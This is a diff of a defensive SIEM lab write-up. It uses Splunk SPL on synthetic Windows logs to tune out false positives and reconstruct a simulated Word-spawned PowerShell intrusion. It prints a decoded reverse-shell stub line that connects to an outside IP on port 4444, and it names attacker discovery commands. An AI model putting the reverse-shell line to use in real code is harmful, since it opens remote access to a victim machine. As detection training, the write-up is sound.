@@ -1,88 +1,88 @@
 # 04 - SIEM Log Analysis, False-Positive Tuning & Event Correlation (Splunk SPL)
 
-## 📌 Objective & Scenario
-Ingested and investigated Windows endpoint process creation (`Event ID 4688`) and authentication (`Event ID 4625`) logs in **Splunk Enterprise** from a simulated corporate workstation (`WIN11-FIN-04`). The goal of this lab was to filter out routine administrative noise (false positives), isolate anomalous PowerShell execution, decode an obfuscated payload, and correlate follow-on post-exploitation events across the attack lifecycle.
+> **Data note:** `windows_endpoint_logs.csv` is a small **synthetic** dataset of 11 Windows events, [created by me / generated with AI assistance and reviewed by me], designed to mimic a Word-to-PowerShell attack. Hostnames, users, and IPs are illustrative. `185.220.101[.]45` sits in a public range I used for practice and isn't claimed to be real attacker infrastructure.
+
+## Objective
+Practice SIEM triage in a local **Splunk Enterprise** install: baseline PowerShell activity, tune out routine administrative noise, decode an obfuscated command, and correlate surrounding events into a timeline mapped to MITRE ATT&CK.
+
+## Tools & Environment
+* **SIEM:** Splunk Enterprise (SPL), local install
+* **Decoding:** CyberChef (Base64, UTF-16LE)
+* **Data:** `windows_endpoint_logs.csv` (Event IDs 4688 process creation, 4625 failed logon, one 4624 logon)
 
 ---
 
-## 🛠️ Tools & Environment
-* **SIEM Platform:** Splunk Enterprise (SPL)
-* **Payload Deobfuscation:** CyberChef (Base64 & UTF-16LE decoding)
-* **Telemetry Dataset:** Windows Security & Process Creation Logs (`windows_endpoint_logs.csv`)
+## Investigation Walkthrough
 
----
+### 1. Ingestion & Field Verification
+Uploaded the CSV into Splunk (`index="main"`) and confirmed these fields: `timestamp`, `user`, `event_id`, `parent_process`, `process_name`, `command_line`, `dest_ip`, `dest_port`, `status`.
+**Note:** the CSV has a `host` column, but Splunk's built-in `host` field showed the machine I imported from, so I filtered on `user` instead.
 
-## 🔍 Investigation Walkthrough
+![Splunk ingestion](screenshots/01-splunk-ingestion.png)
 
-### 1. Log Ingestion & Field Verification
-Uploaded the Windows endpoint telemetry CSV into Splunk (`index="main"`) and verified field extraction across `timestamp`, `user`, `event_id`, `parent_process`, `process_name`, `command_line`, `dest_ip`, and `dest_port`.
-
-![Splunk Data Ingestion](screenshots/01-splunk-ingestion.png)
-
----
-
-### 2. Broad Baseline Hunt (High Alert Noise)
-Executed an initial broad search to identify all `powershell.exe` activity on the workstation:
-
+### 2. Baseline Hunt: All PowerShell Activity
 ```spl
 index="main" process_name="powershell.exe"
 | table timestamp, user, parent_process, command_line, dest_ip, dest_port
 ```
+Returned **4 events**. Three were SYSTEM-context scripts that appeared routine (`health_check.ps1`, `backup_sync.ps1`, `Get-WindowsUpdateLog`). One was a hidden, encoded command run by `m.santos` with `WINWORD.EXE` as its parent.
 
-**Analyst Note:** The baseline query returned **4 events**. Reviewing parent-child process relationships and file paths confirmed that **3 of the 4 events (75%)** were benign, scheduled IT administrative scripts (`health_check.ps1`, `Get-WindowsUpdateLog`, and `backup_sync.ps1`) running under the `SYSTEM` account.
-
-![Baseline PowerShell Query](screenshots/02-baseline-powershell.png)
-
----
+![Baseline query](screenshots/02-baseline-powershell.png)
 
 ### 3. False-Positive Tuning
-To eliminate administrative alert fatigue and isolate true threats, refined the SPL query to exclude `SYSTEM` context activity and verified internal IT script directories (`C:\ProgramData\IT_Admin\`):
-
 ```spl
 index="main" process_name="powershell.exe" user!="SYSTEM" NOT command_line="*\\IT_Admin\\*"
 | table timestamp, user, parent_process, command_line, dest_ip, dest_port
 ```
+In this sample, the 4 results narrowed to **1**: `WINWORD.EXE` spawning `powershell.exe -nop -w hidden -enc ...` with a connection to `185.220.101[.]45:4444`.
 
-**Finding:** Filtering out routine baseline noise reduced results by 75% and isolated **1 high-fidelity alert** at `09:14:11Z` under user `m.santos`. In this event, Microsoft Word (`WINWORD.EXE`) spawned a hidden, Base64-encoded PowerShell command (`-nop -w hidden -enc`) initiating an outbound connection to `185.220.101.45` over TCP port `4444`.
+**Tuning risk:** excluding all SYSTEM activity and any command line containing `IT_Admin` could hide real attacks, because attackers also run as SYSTEM and can include that text in a command line. In production I'd allow-list exact script paths plus file hash or signature and review exclusions regularly.
 
-![Tuned PowerShell Alert](screenshots/03-tuned-powershell-alert.png)
+![Tuned query](screenshots/03-tuned-powershell-alert.png)
 
----
-
-### 4. Payload Deobfuscation (CyberChef)
-Extracted the Base64 string from the suspicious command line and decoded it in **CyberChef** (`From Base64` -> `Decode text: UTF-16LE`), confirming a PowerShell TCP reverse-shell script connecting to `185.220.101.45:4444`:
-
+### 4. Payload Decoding (CyberChef)
+Decoded the `-enc` string with `From Base64` then `Decode text: UTF-16LE`:
 ```powershell
 $client = New-Object System.Net.Sockets.TCPClient('185.220.101.45',4444)
 ```
+This opens a TCP connection to `185.220.101[.]45:4444`, consistent with the first stage of a reverse shell. The sample string contained only this line, so I can't confirm what came next.
 
-![CyberChef Decoded Payload](screenshots/05-cyberchef-decoded-payload.png)
+![CyberChef decode](screenshots/05-cyberchef-decoded-payload.png)
 
----
-
-### 5. Chronological Event Correlation (Attack Chain Reconstruction)
-Pivoted on host `WIN11-FIN-04` and user `m.santos` to correlate surrounding log entries and reconstruct the full sequence of attacker activity:
-
+### 5. Event Correlation
 ```spl
-index="main" host="WIN11-FIN-04" user="m.santos"
+index="main" user="m.santos"
 | sort timestamp
 | table timestamp, event_id, parent_process, process_name, command_line, dest_ip, dest_port, status
 ```
+![Correlated timeline](screenshots/04-correlated-timeline.png)
 
-![Correlated Attack Timeline](screenshots/04-correlated-timeline.png)
+| Time (UTC) | Process | What the logs show | MITRE ATT&CK |
+|---|---|---|---|
+| 09:14:05 | `WINWORD.EXE` | Launched by `OUTLOOK.EXE` with `Invoice_Q4_Urgent.docm` (email attachment opening is inferred from this lineage; no email or macro logs) | T1566.001 (inferred), T1204.002 |
+| 09:14:11 | `powershell.exe` | Hidden, encoded command with `WINWORD.EXE` as parent; connection to `185.220.101[.]45:4444` | T1059.001, T1027, T1571 |
+| 09:14:18 | `whoami.exe` | `whoami /all` | T1033 |
+| 09:14:25 | `net.exe` | `net group "Domain Admins" /domain`; connection to `10.10.1.2` port 389 as recorded | T1069.002 |
+| 09:15:10 / 09:15:12 | 4625 | Two failed Logon Type 3 attempts to `WIN11-HR-02` (`10.10.2.19:445`); suggests attempted lateral movement | T1021.002 (attempted) |
 
-| Timestamp (UTC) | Event / Process | Observed Activity | MITRE ATT&CK Mapping |
-| :--- | :--- | :--- | :--- |
-| `09:14:05Z` | `WINWORD.EXE` | User opened macro-enabled email attachment `Invoice_Q4_Urgent.docm` via Outlook | **T1566.001** (Spearphishing Attachment) |
-| `09:14:11Z` | `powershell.exe` | Word spawned hidden encoded PowerShell connecting to `185.220.101.45:4444` | **T1059.001** (PowerShell) / **T1071** (C2) |
-| `09:14:18Z` | `whoami.exe` | Executed `whoami /all` to enumerate local user privileges | **T1033** (System Owner/User Discovery) |
-| `09:14:25Z` | `net.exe` | Queried `Domain Admins` group membership over LDAP (`port 389`) | **T1087.002** (Domain Account Discovery) |
-| `09:15:10Z` | `Event ID 4625` | Multiple failed SMB authentication attempts (`Logon Type 3`) to `WIN11-HR-02` (`10.10.2.19`) | **T1021.002** (SMB/Windows Admin Shares) |
+Two failures aren't enough to call it password guessing.
+
+### 6. Detection Idea (not deployed)
+```spl
+index="main" event_id=4688 parent_process IN ("WINWORD.EXE","EXCEL.EXE","POWERPNT.EXE") process_name IN ("powershell.exe","cmd.exe","wscript.exe","mshta.exe")
+```
+Alerts when an Office app spawns a command interpreter. Expected result on this sample: [1 event, or what you saw if you ran it].
 
 ---
 
-## 🛡️ Containment & Detection Recommendations
-1. **Host Isolation:** Immediately isolate `WIN11-FIN-04` from the corporate network to sever the active C2 session and prevent lateral movement.
-2. **Account & Session Reset:** Revoke active authentication tokens and force a password reset for user `m.santos`.
-3. **Network Blocking:** Block outbound traffic to malicious IP `185.220.101.45` and restrict non-standard outbound ports (such as TCP `4444`) at the perimeter firewall.
-4. **SIEM Rule Engineering:** Implement a high-priority detection rule alerting whenever Microsoft Office processes (`WINWORD.EXE`, `EXCEL.EXE`) spawn command-line interpreters (`powershell.exe`, `cmd.exe`).
+## Recommended Containment (not performed; simulation)
+1. Isolate the host to cut the connection and limit lateral movement.
+2. Reset credentials and revoke sessions for `m.santos`.
+3. Block `185.220.101[.]45` and restrict outbound TCP 4444.
+4. Deploy the Office-spawns-interpreter alert above.
+
+## Limitations
+* Synthetic, 11 events, single host
+* No email, proxy, or EDR telemetry, so ATT&CK mappings are inferred from process and network records
+* The payload sample was a single line
+* Tuning rules shown are simplified and would need hardening in production
